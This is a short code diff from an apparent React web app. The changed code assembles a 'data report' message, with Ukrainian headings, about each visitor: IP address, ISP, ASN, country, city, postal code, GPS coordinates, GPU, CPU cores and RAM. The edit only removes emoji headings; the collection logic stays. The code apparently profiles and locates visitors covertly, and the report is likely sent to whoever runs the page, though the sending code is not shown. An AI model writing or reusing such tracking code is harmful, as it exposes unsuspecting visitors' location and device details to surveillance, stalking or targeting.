@@ -315,19 +315,17 @@ export default function App() {
                 const timeZone = Intl.DateTimeFormat().resolvedOptions().timeZone;
 
                 const message = `
-🕵️‍♂️ *ULTIMATE DATA REPORT*
-
-🌐 *МЕРЕЖА:*
+*МЕРЕЖА:*
 - IP: \`${geo.ip || "Blocked/Unknown"}\`
 - Провайдер: ${geo.org || "Unknown"}
 - ASN: ${geo.asn || "Unknown"}
 
-📍 *ЛОКАЦІЯ:*
+*ЛОКАЦІЯ:*
 - Країна: ${geo.country_name || "Unknown"}
 - Місто: ${geo.city || "Unknown"} (${geo.postal || "N/A"})
 - GPS: ${gpsText}
 
-💻 *ЗАЛІЗО:*
+*ЗАЛІЗО:*
 - GPU: \`${gpu}\`
 - CPU Cores: ${cores}
 - RAM: ${memory}
